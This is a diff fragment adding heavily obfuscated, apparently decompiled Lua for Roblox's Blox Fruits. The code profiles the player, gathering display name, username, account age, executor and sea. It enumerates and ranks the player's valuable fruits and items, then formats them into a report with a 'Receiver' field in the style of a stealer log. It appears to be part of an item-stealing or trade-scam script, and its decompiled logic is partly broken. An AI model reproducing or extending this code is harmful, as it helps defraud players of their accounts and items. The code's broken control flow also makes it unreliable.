+		r1[21] = r1[20](r1[22], r1[23]);
+		r1[18] = r1[19][r1[21]];
+		r1[20] = r74_local;
+		r1[21] = callback_fn_28_ref_3;
+		r1[23] = "\162]\148";
+		r1[24] = 23268579387987;
+		r1[22] = r1[21](r1[23], r1[24]);
+		r1[39] = 20356738016519;
+		r1[19] = r1[20][r1[22]];
+		r1[21] = r74_local;
+		r1[24] = "\201E&<,";
+		r1[30] = 16349306691005;
+		r1[22] = callback_fn_28_ref_3;
+		r1[37] = 10551374910257;
+		r1[23] = r1[22](r1[24], r1[25]);
+		r1[49] = 4658974132345;
+		r1[20] = r1[21][r1[23]];
+		r1[42] = 11931991823796;
+		r1[22] = r74_local;
+		r1[33] = 33286537313420;
+		r1[25] = "\224\237\004ck\249";
+		r1[23] = callback_fn_28_ref_3;
+		r1[40] = 29558308025796;
+		r1[24] = r1[23](r1[25], r1[26]);
+		r1[43] = 26682686615689;
+		r1[26] = "\164\230P\213\225";
+		r1[21] = r1[22][r1[24]];
+		r1[23] = r74_local;
+		r1[24] = callback_fn_28_ref_3;
+		r1[25] = r1[24](r1[26], r1[27]);
+		r1[22] = r1[23][r1[25]];
+		r1[27] = "\172\210\228d\185";
+		r1[24] = r74_local;
+		r1[25] = callback_fn_28_ref_3;
+		r1[26] = r1[25](r1[27], r1[28]);
+		r1[23] = r1[24][r1[26]];
+		r1[25] = r74_local;
+		r1[34] = 3667287705259;
+		r1[28] = "5,\255s@\235\203";
+		r1[26] = callback_fn_28_ref_3;
+		r1[27] = r1[26](r1[28], r1[29]);
+		r1[24] = r1[25][r1[27]];
+		r1[26] = r74_local;
+		r1[29] = "\153\179\229C{m\180";
+		r1[27] = callback_fn_28_ref_3;
+		r1[48] = 28811327501416;
+		r1[28] = r1[27](r1[29], r1[30]);
+		r1[25] = r1[26][r1[28]];
+		r1[30] = "\236\173>\204\'@<<";
+		r1[32] = 3167460820418;
+		r1[27] = r74_local;
+		r1[28] = callback_fn_28_ref_3;
+		r1[8] = nil;
+		r1[29] = r1[28](r1[30], r1[31]);
+		r1[31] = "\178\168`\253\025\190";
+		r1[26] = r1[27][r1[29]];
+		r1[28] = r74_local;
+		r1[29] = callback_fn_28_ref_3;
+		r1[30] = r1[29](r1[31], r1[32]);
+		r1[27] = r1[28][r1[30]];
+		r1[29] = r74_local;
+		r1[32] = "\208\n\239\208\012\231\155";
+		r1[30] = callback_fn_28_ref_3;
+		r1[31] = r1[30](r1[32], r1[33]);
+		r1[28] = r1[29][r1[31]];
+		r1[33] = "t\220\167\204\196";
+		r1[30] = r74_local;
+		r1[31] = callback_fn_28_ref_3;
+		r1[44] = 29036363527377;
+		r1[32] = r1[31](r1[33], r1[34]);
+		r1[45] = 34466519760561;
+		r1[34] = "\030>6\223\175\227";
+		r1[29] = r1[30][r1[32]];
+		r1[31] = r74_local;
+		r1[32] = callback_fn_28_ref_3;
+		r1[33] = r1[32](r1[34], r1[35]);
+		r1[30] = r1[31][r1[33]];
+		r1[32] = r74_local;
+		r1[35] = "\1845\225.\173";
+		r1[33] = callback_fn_28_ref_3;
+		r1[34] = r1[33](r1[35], r1[36]);
+		r1[31] = r1[32][r1[34]];
+		r1[33] = r74_local;
+		r1[36] = "\177\"\255^t";
+		r1[34] = callback_fn_28_ref_3;
+		r1[35] = r1[34](r1[36], r1[37]);
+		r1[32] = r1[33][r1[35]];
+		r1[34] = r74_local;
+		r1[35] = callback_fn_28_ref_3;
+		r1[37] = "c\224\237\134$";
+		r1[6] = nil;
+		r1[36] = r1[35](r1[37], r1[38]);
+		r1[46] = 15675231919235;
+		r1[33] = r1[34][r1[36]];
+		r1[35] = r74_local;
+		r1[38] = "\241\198\201\232\129\020\229";
+		r1[36] = callback_fn_28_ref_3;
+		r1[37] = r1[36](r1[38], r1[39]);
+		r1[39] = "\015>\167\006";
+		r1[34] = r1[35][r1[37]];
+		r1[36] = r74_local;
+		r1[37] = callback_fn_28_ref_3;
+		r1[38] = r1[37](r1[39], r1[40]);
+		r1[35] = r1[36][r1[38]];
+		r1[37] = r74_local;
+		r1[38] = callback_fn_28_ref_3;
+		r1[40] = "\202\252=\003";
+		r1[39] = r1[38](r1[40], r1[41]);
+		r1[36] = r1[37][r1[39]];
+		r1[38] = r74_local;
+		r1[39] = callback_fn_28_ref_3;
+		r1[41] = "g\000\247";
+		r1[40] = r1[39](r1[41], r1[42]);
+		r1[37] = r1[38][r1[40]];
+		r1[39] = r74_local;
+		r1[40] = callback_fn_28_ref_3;
+		r1[42] = "\216\237h\150\186";
+		r1[41] = r1[40](r1[42], r1[43]);
+		r1[38] = r1[39][r1[41]];
+		r1[40] = r74_local;
+		r1[43] = "\018A\134\021\019";
+		r1[41] = callback_fn_28_ref_3;
+		r1[42] = r1[41](r1[43], r1[44]);
+		r1[39] = r1[40][r1[42]];
+		r1[41] = r74_local;
+		r1[42] = callback_fn_28_ref_3;
+		r1[44] = "\242\166/\153";
+		r1[43] = r1[42](r1[44], r1[45]);
+		r1[45] = "\130<\221\194`w";
+		r1[40] = r1[41][r1[43]];
+		r1[42] = r74_local;
+		r1[43] = callback_fn_28_ref_3;
+		r1[44] = r1[43](r1[45], r1[46]);
+		r1[41] = r1[42][r1[44]];
+		r1[46] = "\143YU>\020";
+		r1[43] = r74_local;
+		r1[44] = callback_fn_28_ref_3;
+		r1[45] = r1[44](r1[46], r1[47]);
+		r1[42] = r1[43][r1[45]];
+		r1[44] = r74_local;
+		r1[47] = "\201\167\209y";
+		r1[45] = callback_fn_28_ref_3;
+		r1[46] = r1[45](r1[47], r1[48]);
+		r1[43] = r1[44][r1[46]];
+		r1[50] = 3764770834137;
+		r1[48] = "\211\172~\171<6";
+		r1[45] = r74_local;
+		r1[46] = callback_fn_28_ref_3;
+		r1[47] = r1[46](r1[48], r1[49]);
+		r1[44] = r1[45][r1[47]];
+		r1[12] = {
+				r1[13],
+				r1[14],
+				r1[15],
+				r1[16],
+				r1[17],
+				r1[18],
+				r1[19],
+				r1[20],
+				r1[21],
+				r1[22],
+				r1[23],
+				r1[24],
+				r1[25],
+				r1[26],
+				r1[27],
+				r1[28],
+				r1[29],
+				r1[30],
+				r1[31],
+				r1[32],
+				r1[33],
+				r1[34],
+				r1[35],
+				r1[36],
+				r1[37],
+				r1[38],
+				r1[39],
+				r1[40],
+				r1[41],
+				r1[42],
+				r1[43],
+				r1[44],
+			};
+		r1[28] = 33659797732666;
+		r1[18] = "\0188\0166\031\024(";
+		r1[20] = 30252769703687;
+		r1[19] = 14664554338988;
+		cell_11 = r1[12];
+		r1[15] = r74_local;
+		r1[16] = callback_fn_28_ref_3;
+		r1[17] = r1[16](r1[18], r1[19]);
+		r1[31] = 14450973235785;
+		r1[14] = r1[15][r1[17]];
+		r1[36] = 31408064493857;
+		r1[22] = 6639049280531;
+		r1[23] = 33392687660221;
+		r1[16] = r74_local;
+		r1[17] = callback_fn_28_ref_3;
+		r1[34] = 18118260941044;
+		r1[19] = "?\174\198\175[\185";
+		r1[24] = 26800526028991;
+		r1[18] = r1[17](r1[19], r1[20]);
+		r1[15] = r1[16][r1[18]];
+		r1[17] = r74_local;
+		r1[18] = callback_fn_28_ref_3;
+		r1[20] = "\000s\166\186\196\246\138";
+		r1[21] = 3531946641004;
+		r1[19] = r1[18](r1[20], r1[21]);
+		r1[16] = r1[17][r1[19]];
+		r1[18] = r74_local;
+		r1[21] = "\177\160\136\008";
+		r1[19] = callback_fn_28_ref_3;
+		r1[20] = r1[19](r1[21], r1[22]);
+		r1[17] = r1[18][r1[20]];
+		r1[22] = "\213\027b2\242";
+		r1[19] = r74_local;
+		r1[20] = callback_fn_28_ref_3;
+		r1[25] = 12734669838122;
+		r1[21] = r1[20](r1[22], r1[23]);
+		r1[18] = r1[19][r1[21]];
+		r1[20] = r74_local;
+		r1[21] = callback_fn_28_ref_3;
+		r1[33] = 29665361540598;
+		r1[23] = "\224j\011\005";
+		r1[22] = r1[21](r1[23], r1[24]);
+		r1[19] = r1[20][r1[22]];
+		r1[21] = r74_local;
+		r1[22] = callback_fn_28_ref_3;
+		r1[24] = "m\194\002\235\222";
+		r1[23] = r1[22](r1[24], r1[25]);
+		r1[30] = 31563196332393;
+		r1[26] = 9108280660113;
+		r1[20] = r1[21][r1[23]];
+		r1[25] = "&\\\251)";
+		r1[22] = r74_local;
+		r1[23] = callback_fn_28_ref_3;
+		r1[24] = r1[23](r1[25], r1[26]);
+		r1[29] = 1274658964049;
+		r1[27] = 15213889641388;
+		r1[26] = "\2146\159\249\2040";
+		r1[21] = r1[22][r1[24]];
+		r1[23] = r74_local;
+		r1[39] = 16580430405160;
+		r1[24] = callback_fn_28_ref_3;
+		r1[25] = r1[24](r1[26], r1[27]);
+		r1[27] = "y\146/\167";
+		r1[22] = r1[23][r1[25]];
+		r1[24] = r74_local;
+		r1[25] = callback_fn_28_ref_3;
+		r1[26] = r1[25](r1[27], r1[28]);
+		r1[35] = 20610244633981;
+		r1[23] = r1[24][r1[26]];
+		r1[25] = r74_local;
+		r1[32] = 4442119784468;
+		r1[28] = "e\200\245\158\017";
+		r1[26] = callback_fn_28_ref_3;
+		r1[27] = r1[26](r1[28], r1[29]);
+		r1[24] = r1[25][r1[27]];
+		r1[29] = "\144\179s\134";
+		r1[37] = 28669635867686;
+		r1[43] = 14541886298739;
+		r1[26] = r74_local;
+		r1[27] = callback_fn_28_ref_3;
+		r1[28] = r1[27](r1[29], r1[30]);
+		r1[25] = r1[26][r1[28]];
+		r1[27] = r74_local;
+		r1[30] = "d\196\011";
+		r1[28] = callback_fn_28_ref_3;
+		r1[29] = r1[28](r1[30], r1[31]);
+		r1[26] = r1[27][r1[29]];
+		r1[28] = r74_local;
+		r1[1] = nil;
+		r1[29] = callback_fn_28_ref_3;
+		r1[31] = "Q\162H\231\194\140";
+		r1[30] = r1[29](r1[31], r1[32]);
+		r1[27] = r1[28][r1[30]];
+		r1[32] = "+\191\140\239\224x!";
+		r1[29] = r74_local;
+		r1[40] = 23043571788266;
+		r1[30] = callback_fn_28_ref_3;
+		r1[31] = r1[30](r1[32], r1[33]);
+		r1[28] = r1[29][r1[31]];
+		r1[30] = r74_local;
+		r1[31] = callback_fn_28_ref_3;
+		r1[33] = "\186\1305\221";
+		r1[7] = nil;
+		r1[32] = r1[31](r1[33], r1[34]);
+		r1[29] = r1[30][r1[32]];
+		r1[42] = 28512422228957;
+		r1[44] = 30574289598365;
+		r1[34] = "\136D\149\228$`";
+		r1[31] = r74_local;
+		r1[32] = callback_fn_28_ref_3;
+		r1[33] = r1[32](r1[34], r1[35]);
+		r1[30] = r1[31][r1[33]];
+		r1[35] = "^UOC";
+		r1[32] = r74_local;
+		r1[33] = callback_fn_28_ref_3;
+		r1[34] = r1[33](r1[35], r1[36]);
+		r1[31] = r1[32][r1[34]];
+		r1[36] = "\233\170UN\r";
+		r1[33] = r74_local;
+		r1[34] = callback_fn_28_ref_3;
+		r1[35] = r1[34](r1[36], r1[37]);
+		r1[32] = r1[33][r1[35]];
+		r1[34] = r74_local;
+		r1[38] = 500599668969;
+		r1[35] = callback_fn_28_ref_3;
+		r1[37] = "\164\227\168\141";
+		r1[36] = r1[35](r1[37], r1[38]);
+		r1[41] = 1537926070988;
+		r1[38] = "\nF\214\136";
+		r1[33] = r1[34][r1[36]];
+		r1[35] = r74_local;
+		r1[36] = callback_fn_28_ref_3;
+		r1[37] = r1[36](r1[38], r1[39]);
+		r1[34] = r1[35][r1[37]];
+		r1[39] = "\187\178\204T\0158";
+		r1[36] = r74_local;
+		r1[37] = callback_fn_28_ref_3;
+		r1[38] = r1[37](r1[39], r1[40]);
+		r1[40] = "@\246O_+\130r";
+		r1[35] = r1[36][r1[38]];
+		r1[37] = r74_local;
+		r1[38] = callback_fn_28_ref_3;
+		r1[39] = r1[38](r1[40], r1[41]);
+		r1[36] = r1[37][r1[39]];
+		r1[38] = r74_local;
+		r1[41] = "f\212\134\009";
+		r1[39] = callback_fn_28_ref_3;
+		r1[40] = r1[39](r1[41], r1[42]);
+		r1[37] = r1[38][r1[40]];
+		r1[42] = "\203\003F\'\232+";
+		r1[39] = r74_local;
+		r1[40] = callback_fn_28_ref_3;
+		r1[41] = r1[40](r1[42], r1[43]);
+		r1[43] = "\159\181X\206";
+		r1[38] = r1[39][r1[41]];
+		r1[40] = r74_local;
+		r1[41] = callback_fn_28_ref_3;
+		r1[45] = 29086128207080;
+		r1[42] = r1[41](r1[43], r1[44]);
+		r1[39] = r1[40][r1[42]];
+		r1[12] = {
+				[r1[14]] = r1[15],
+				[r1[16]] = r1[17],
+				[r1[18]] = r1[19],
+				[r1[20]] = r1[21],
+				[r1[22]] = r1[23],
+				[r1[24]] = r1[25],
+				[r1[26]] = r1[27],
+				[r1[28]] = r1[29],
+				[r1[30]] = r1[31],
+				[r1[32]] = r1[33],
+				[r1[34]] = r1[35],
+				[r1[36]] = r1[37],
+				[r1[38]] = r1[39],
+			};
+		r1[16] = 0;
+		r1[25] = "o\151(\217";
+		r1[21] = "\205f|p\198H";
+		r1[15] = function(arg1, arg2, arg3)
+				local r74, r100;
+				local r20 = arg1;
+				local pc = not arg1;
+				if not arg1 then
+					return jlqD8mzvh6m7L;
+				else
+					pc = r20:lower();
+					r74 = pc;
+					pc = ipairs;
+					for _, value in ipairs(cell_11) do
+						while true do
+							r100 = value:lower();
+							pc = r74:find(r100, 1, true);
+							if pc then
+								break;
+							end;
+						end;
+						return cell_12[value];
+					end;
+					return SgS9RIbQhrWl;
+				end;
+			end;
+		r1[22] = 21421525296887;
+		r1[44] = 22371141314737;
+		cell_13 = r1[15];
+		r1[42] = 28314768307073;
+		r1[18] = r74_local;
+		r1[48] = 19335018521387;
+		r1[19] = callback_fn_28_ref_3;
+		r1[20] = r1[19](r1[21], r1[22]);
+		r1[26] = 20286740489446;
+		r1[17] = r1[18][r1[20]];
+		r1[23] = "\028\252\167y\244\214\224W";
+		r1[27] = "\134\233\237\207x\227\012\227\009";
+		r1[20] = r74_local;
+		r1[29] = "\187 \177p\242\196 O";
+		r1[24] = 34876092350320;
+		r1[18] = 1;
+		r1[28] = 16489922895358;
+		r1[21] = callback_fn_28_ref_3;
+		r1[22] = r1[21](r1[23], r1[24]);
+		r1[19] = r1[20][r1[22]];
+		r1[22] = r74_local;
+		r1[20] = 2;
+		r1[23] = callback_fn_28_ref_3;
+		r1[31] = "df;e,^\207";
+		r1[47] = 6476775541703;
+		r1[24] = r1[23](r1[25], r1[26]);
+		r1[21] = r1[22][r1[24]];
+		r1[24] = r74_local;
+		r1[22] = 3;
+		r1[25] = callback_fn_28_ref_3;
+		r1[26] = r1[25](r1[27], r1[28]);
+		r1[13] = nil;
+		r1[23] = r1[24][r1[26]];
+		r1[26] = r74_local;
+		r1[14] = nil;
+		r1[32] = 26925789769978;
+		r1[27] = callback_fn_28_ref_3;
+		r1[24] = 4;
+		r1[30] = 3223666886109;
+		r1[28] = r1[27](r1[29], r1[30]);
+		r1[37] = 26666816745601;
+		r1[25] = r1[26][r1[28]];
+		r1[26] = 5;
+		r1[3] = nil;
+		r1[28] = r74_local;
+		r1[35] = 21542673835823;
+		r1[40] = 998055936464;
+		r1[29] = callback_fn_28_ref_3;
+		r1[30] = r1[29](r1[31], r1[32]);
+		r1[27] = r1[28][r1[30]];
+		r1[15] = {
+				[r1[16]] = r1[17],
+				[r1[18]] = r1[19],
+				[r1[20]] = r1[21],
+				[r1[22]] = r1[23],
+				[r1[24]] = r1[25],
+				[r1[26]] = r1[27],
+			};
+		r1[31] = 12859106531171;
+		r1[17] = function(arg1, arg2, arg3)
+				local callback_fn = function(arg1, arg2, arg3, arg4)
+						local r39 = 14698238450364;
+						local r74 = r74_local;
+						local text = "TX k\237\210\144\193\254";
+						local callback_fn_28_ref_3_ref = callback_fn_28_ref_3;
+						local player_gui = local_player_fn:FindFirstChild("PlayerGui");
+						local player_gui_ref = player_gui;
+						local pc = not player_gui;
+						if not player_gui then
+							return Z4bsxHAKRjvlI9;
+						else
+							text = "\030\130\150\230";
+							callback_fn_28_ref_3_ref = callback_fn_28_ref_3;
+							r39 = 30024192931485;
+							player_gui = "Main";
+							pc = player_gui_ref:FindFirstChild("Main");
+							r74 = pc;
+							pc = not pc;
+							if not (not (not (not (not (not (not pc)))))) then
+								return qHxW6b3gXU93J1;
+							else
+								r39 = "EI\218?\180\158\030";
+								text = 4476087502884;
+								player_gui = "Version";
+								pc = r74:FindFirstChild("Version");
+								callback_fn_28_ref_3_ref = pc;
+								pc = not pc;
+								if not (not (not (not (not (not (not pc)))))) then
+									return B53nDvG9Gd7s;
+								else
+									player_gui = callback_fn_28_ref_3_ref.ContentText;
+									if not callback_fn_28_ref_3_ref.ContentText then
+										if not callback_fn_28_ref_3_ref.Text then
+											callback_fn_28_ref_3("", 2951513146718);
+										end;
+									end;
+									player_gui = tostring(player_gui);
+									pc = player_gui:lower();
+									r39 = r74_local;
+									player_gui = pc:match("sea%s*([0-9]+)");
+									text = player_gui;
+									player_gui = not player_gui;
+									if not (not (not (not (not (not (not player_gui)))))) then
+										return player_gui;
+									else
+										r39 = tonumber(text);
+										player_gui = r39 == 1;
+										if r39 == 1 then
+											return r39;
+										else
+											return player_gui;
+										end;
+									end;
+								end;
+							end;
+						end;
+					end;
+				local values = { pcall(callback_fn) };
+				local r20 = values[2];
+				if values[1] then
+					return r20;
+				else
+					return yKlriB11YgBxFA;
+				end;
+			end;
+		cell_14 = r1[15];
+		cell_15 = r1[17];
+		r1[23] = function(arg1, arg2, arg3)
+				local r78, type;
+				local ret_reg = vector_2_ref_2();
+				local r7 = next(r17_local);
+				r7 = r7 ~= nil;
+				for key, value in pairs(ret_reg) do
+					type = value.Type;
+					r78 = r7 ~= nil;
+					if r7 ~= nil then
+						r78 = value.DisplayName;
+						if not value.DisplayName then
+							if not value.Name then
+								callback_fn_28_ref_3("", 34206506008120);
+							end;
+						end;
+						type = r78:lower();
+						for key in pairs(r17_local) do
+							while true do
+								r17_local(type, key, 1, true);
+								if r17_local then
+									break;
+								end;
+							end;
+							while true do
+ 
+							end;
+							return false, false;
+						end;
+					end;
+				end;
+			end;
+		r1[39] = 32012404374074;
+		r1[19] = function(arg1, arg2, arg3)
+				local r100, r39, items;
+				local r74 = not arg1;
+				local ret_reg = not arg1;
+				if not (not arg1) then
+					callback_fn_28_ref_3("", 17402486382503);
+				end;
+				if ret_reg then
+					return FUQm3XO0qGU7z;
+				else
+					items = {
+							ret_reg,
+							"Small",
+							"Large",
+							"Strong",
+							"Powerful",
+							"Weak",
+							"Overpowered",
+							"Bad",
+							"Odd",
+							"Rich",
+							"Short",
+							"Adorable",
+							"Alive",
+							"Colorful",
+							"Angry",
+							"Good",
+							"Beautiful",
+							"Ugly",
+							"Hot",
+							"Cold",
+							"Evil",
+							"Famous",
+							"Original",
+							"Unoriginal",
+							"Kind",
+							"Nice",
+							"Real",
+							"Expensive",
+							"Wild",
+							"Wide",
+							"Fake",
+							"Proud",
+							"Super",
+							"Strange",
+							"Wrong",
+							"Right",
+							"Talented",
+							"Complex",
+							"Pure",
+							"Fancy",
+							"Lucky",
+							"Fresh",
+							"Fantastic",
+							"Dull",
+							"Dizzy",
+							"Eternal",
+							"Mental",
+							"Infinite",
+							"Rogue",
+						};
+					r74 = items;
+					items = {
+							ret_reg,
+							"Robson",
+							"Krazy",
+							"Fruit",
+							"Realm",
+							"World",
+							"Place",
+							"Experience",
+							"Dog",
+							"Cat",
+							"Guy",
+							"Bird",
+							"Legion",
+							"Gank",
+							"Family",
+							"Sun",
+							"Moon",
+							"Gun",
+							"Sword",
+							"Melee",
+							"Defense",
+							"Bomb",
+							"Spike",
+							"Chop",
+							"Spring",
+							"Smoke",
+							"Flame",
+							"Ice",
+							"Sand",
+							"Dark",
+							"Light",
+							"Rubber",
+							"Barrier",
+							"Magma",
+							"Leopard",
+							"Quake",
+							"Buddha",
+							"Spider",
+							"Phoenix",
+							"Rumble",
+							"Love",
+							"Door",
+							"Paw",
+							"Gravity",
+							"Dough",
+							"Venom",
+							"Control",
+							"Dragon",
+							"Falcon",
+							"Diamond",
+							"Kilo",
+							"Shark",
+							"Human",
+							"Angel",
+							"Rabbit",
+							"Spin",
+							"Topic",
+							"Red",
+							"Blue",
+							"Green",
+							"Yellow",
+							"Soul",
+							"Shadow",
+						};
+					r100 = callback_fn_28_ref_3("", 4217648465835);
+					ret_reg.gsub(ret_reg, "-", r74_local[r100]);
+					tonumber("0x" .. ret_reg);
+					r39 = ret_reg(ret_reg);
+					r39.NextInteger(r39, 1, #r74);
+					r39.NextInteger(r39, 1, #items);
+					ret_reg("%04d", r39:NextInteger(1, 9999));
+					return ret_reg;
+				end;
+			end;
+		r1[18] = function(arg1, arg2, arg3, arg4)
+				local r74 = r74_local;
+				local ret_reg = 2753915549;
+				local place_id = game.PlaceId;
+				if ((game.PlaceId == 2753915549) == 2753915549) == 2753915549 then
+					return PFLSNwRoTVik2;
+				else
+					r74 = place_id == 4442272183;
+					ret_reg = place_id == 4442272183;
+					if place_id == 4442272183 then
+						return CV4qAfFsNxbC7;
+					else
+						r74 = place_id == 7449423635;
+						ret_reg = place_id == 7449423635;
+						if place_id == 7449423635 then
+							return HwcaBEWHkeAf;
+						else
+							ret_reg = cell_15();
+							r74 = ret_reg;
+							if ret_reg then
+								return r74;
+							else
+								return nil;
+							end;
+						end;
+					end;
+				end;
+			end;
+		cell_16 = r1[18];
+		r1[21] = function(arg1, arg2)
+				return nil;
+			end;
+		r1[30] = "7\249q1R\012\151";
+		r1[20] = function(arg1, arg2, arg3, arg4, arg5)
+				return "tostring";
+			end;
+		cell_18 = r1[20];
+		cell_19 = r1[21];
+		r1[34] = 7591689489871;
+		r1[22] = function(arg1, arg2, arg3, arg4, arg5)
+				local unpack_fn = unpack or table.unpack;
+				local r74 = identifyexecutor;
+				if identifyexecutor then
+					identifyexecutor();
+				end;
+				r74 = r74;
+				ret_reg = cell_16();
+				local r7 = string.format("\240\159\145\164Display Name : %s", local_player_fn.DisplayName);
+				local r26 = string.format("\240\159\134\148Username     : %s", local_player_fn.Name);
+				local r39 = string.format("\240\159\147\133Account Age  : %d days", local_player_fn.AccountAge or 0);
+				local r69 = string.format("\240\159\150\165\239\184\143Executor     : %s", r74);
+				local items = { tostring(ret_reg) };
+				local items_2 = { string.format("\240\159\140\138Sea          : %s", unpack_fn(items)) };
+				local items_3 = {
+						r7,
+						r26,
+						r39,
+						r69,
+						unpack_fn(items_2),
+					};
+				r7 = items_3;
+				ret_reg = arg1 ~= false;
+				if arg1 ~= false then
+					r39 = r55_local;
+					if r55_local then
+						table.concat(r55_local, ", ");
+					end;
+					items_2 = { string.format("\240\159\152\142 Receiver    : %s", r39) };
+					table.insert(r7, unpack_fn(items_2));
+				end;
+				table.concat(r7, "\n");
+				return ret_reg;
+			end;
+		r1[24] = function()
+				local r41, message, r53, r27, message_2, callback_fn_28_ref_3_ref, r38, r55, r66, r10, pairs_fn, r90, r25, r11, r29, flag, r94;
+				local ret_reg = vector_2_ref_2();
+				local items = {};
+				for key, value in pairs(ret_reg) do
+					r53 = 6162022632245;
+					r41 = type(value);
+					r27 = r74_local;
+					message_2 = "S\251\222JO";
+					callback_fn_28_ref_3_ref = callback_fn_28_ref_3;
+					r38 = 6162022632245;
+					message = "table";
+					if r41 == "table" then
+						message = value.Type;
+						r41 = value.Rarity or 0;
+						r27 = cell_14[value.Rarity or 0];
+						if not cell_14[value.Rarity or 0] then
+							tostring(r41);
+						end;
+						callback_fn_28_ref_3_ref = value.DisplayName;
+						r38 = value.Count or 1;
+						message_2 = value.DisplayName:lower();
+						r53 = message == "Premium";
+						r55 = message == "Mutated Fruit";
+						r90 = 25684729163448;
+						r66 = message == "Blox Fruit";
+						r10 = message == "Premium";
+						pairs_fn = pairs;
+						if message == "Premium" then
+							pairs_fn = items_2_ref(callback_fn_28_ref_3_ref);
+							r10 = nil;
+							if r53 then
+ 
+							else
+								if r55 then
+ 
+								else
+									if pairs_fn then
+ 
+									else
+										cell_13(callback_fn_28_ref_3_ref);
+									end;
+								end;
+							end;
+							r90 = nil;
+							r11 = pairs_fn and 0;
+							r29 = pairs_fn and 0 or 1;
+							r25 = 2;
+							if r66 then
+								flag = true;
+								r11 = message_2:find("dragon", 1, true);
+								if r11 then
+ 
+								else
+									flag = message_2:find("galaxy", 1, true);
+									if flag then
+										message_2.find(message_2, "kitsune", 1, true);
+									end;
+								end;
+							end;
+							r94 = string.format("%s [%s] %s - %dx", r10, r27, callback_fn_28_ref_3_ref, r38);
+							table.insert(items, {
+								line = r94,
+								sortType = r90,
+								sortSpecial = r25,
+								sortSkin = r29,
+								sortRarity = vector_ref[r41] or 999,
+								sortValue = value.Value or 0,
+								sortName = callback_fn_28_ref_3_ref,
+							});
+						end;
+					end;
+				end;
+				local callback_fn = function(arg1, arg2, arg3)
+						if arg1.sortType ~= arg2.sortType then
+							return E9usH4gLmQDvJb;
+						else
+							if arg1.sortSpecial ~= arg2.sortSpecial then
+								return ncsxgq1cudJweY;
+							else
+								if arg1.sortSkin ~= arg2.sortSkin then
+									return HKY5m6cekwQvu;
+								else
+									if arg1.sortRarity ~= arg2.sortRarity then
+										return QyJW7eOoLAsgt;
+									else
+										if arg1.sortValue ~= arg2.sortValue then
+											return nil;
+										else
+											return RXk6JzTMwtqjo;
+										end;
+									end;
+								end;
+							end;
+						end;
+					end;
+				table.sort(items, callback_fn);
+				local items_2 = {};
+				for _, value in ipairs(items) do
+					("\207DD7")(items_2, value.line);
+				end;
+				return items_2;
+			end;
+		cell_20 = r1[22];
+		cell_21 = r1[23];
+		r1[43] = 10565013295927;
+		r1[33] = 20410607953184;
+		cell_22 = r1[24];
+		r1[32] = 3201947649491;
+		r1[25] = function(arg1)
+				local r100;
+				local r96;
+				local r31 = cell_22();
+				arg1 = arg1 or 900;
+				local items = {};
+				for _, value in ipairs(r31) do
+					r96 = tostring(value);
+					value = r96;
+					while not (r96 == "and more...") do
+						while 0 + #value <= arg1 do
+							table.insert(items, value);
+						end;
+						if ipairs then
+							ipairs(items, "and more...");
+						end;
+						r100 = ipairs(items, "\n");
+						return "```" .. (r100  .. "```");
+					end;
+				end;
+			end;
+		cell_23 = r1[25];
+		r1[5] = nil;
+		r1[27] = r74_local;
+		r1[28] = callback_fn_28_ref_3;
+		r1[29] = r1[28](r1[30], r1[31]);
+		r1[26] = r1[27][r1[29]];
+		r1[28] = r74_local;
+		r1[41] = 21018292528699;
+		r1[31] = "O\129}\194\137\222\\";
+		r1[29] = callback_fn_28_ref_3;
+		r1[30] = r1[29](r1[31], r1[32]);
+		r1[27] = r1[28][r1[30]];
+		r1[32] = "\130\149!\140\253";
+		r1[29] = r74_local;
+		r1[30] = callback_fn_28_ref_3;
+		r1[18] = nil;
+		r1[36] = 13369141581905;
+		r1[31] = r1[30](r1[32], r1[33]);
+		r1[16] = nil;
+		r1[28] = r1[29][r1[31]];
+		r1[30] = r74_local;
+		r1[38] = 11390674162872;
+		r1[31] = callback_fn_28_ref_3;
+		r1[33] = "\239\194\242\239\007";
+		r1[32] = r1[31](r1[33], r1[34]);
+		r1[49] = 10240531337888;
+		r1[29] = r1[30][r1[32]];
+		r1[31] = r74_local;
+		r1[32] = callback_fn_28_ref_3;
+		r1[34] = "\208\201\1701,";
+		r1[33] = r1[32](r1[34], r1[35]);
+		r1[30] = r1[31][r1[33]];
+		r1[32] = r74_local;
+		r1[33] = callback_fn_28_ref_3;
+		r1[35] = "\0092n\148\242D";
+		r1[34] = r1[33](r1[35], r1[36]);
+		r1[31] = r1[32][r1[34]];
+		r1[33] = r74_local;
+		r1[36] = "%f_\157\180";
+		r1[34] = callback_fn_28_ref_3;
+		r1[35] = r1[34](r1[36], r1[37]);
+		r1[32] = r1[33][r1[35]];
+		r1[34] = r74_local;
+		r1[37] = "\223z\164";
+		r1[35] = callback_fn_28_ref_3;
+		r1[36] = r1[35](r1[37], r1[38]);
+		r1[33] = r1[34][r1[36]];
+		r1[35] = r74_local;
+		r1[36] = callback_fn_28_ref_3;
+		r1[38] = "\169^\136\127\127\204[";
+		r1[37] = r1[36](r1[38], r1[39]);
+		r1[34] = r1[35][r1[37]];
+		r1[36] = r74_local;
+		r1[37] = callback_fn_28_ref_3;
+		r1[39] = "\1874\015\1544M";
+		r1[38] = r1[37](r1[39], r1[40]);
+		r1[35] = r1[36][r1[38]];
+		r1[37] = r74_local;
+		r1[40] = "\227\239\230\150}";
+		r1[38] = callback_fn_28_ref_3;
+		r1[39] = r1[38](r1[40], r1[41]);
+		r1[36] = r1[37][r1[39]];
+		r1[41] = "]\203r\226";
+		r1[38] = r74_local;
+		r1[39] = callback_fn_28_ref_3;
+		r1[40] = r1[39](r1[41], r1[42]);
+		r1[37] = r1[38][r1[40]];
+		r1[42] = "T\198{\201b\135\162";
+		r1[39] = r74_local;
+		r1[40] = callback_fn_28_ref_3;
+		r1[41] = r1[40](r1[42], r1[43]);
+		r1[43] = "\152+e\241\150 ";
+		r1[38] = r1[39][r1[41]];
+		r1[40] = r74_local;
+		r1[41] = callback_fn_28_ref_3;
+		r1[42] = r1[41](r1[43], r1[44]);
+		r1[44] = "4\143\200\158:n";
+		r1[39] = r1[40][r1[42]];
+		r1[41] = r74_local;
+		r1[46] = 32685556677492;
+		r1[42] = callback_fn_28_ref_3;
+		r1[51] = 30877722851370;
+		r1[43] = r1[42](r1[44], r1[45]);
+		r1[40] = r1[41][r1[43]];
+		r1[42] = r74_local;
+		r1[45] = "J)\244\185\216";
+		r1[43] = callback_fn_28_ref_3;
+		r1[44] = r1[43](r1[45], r1[46]);
+		r1[15] = nil;
+		r1[41] = r1[42][r1[44]];
+		r1[43] = r74_local;
+		r1[44] = callback_fn_28_ref_3;
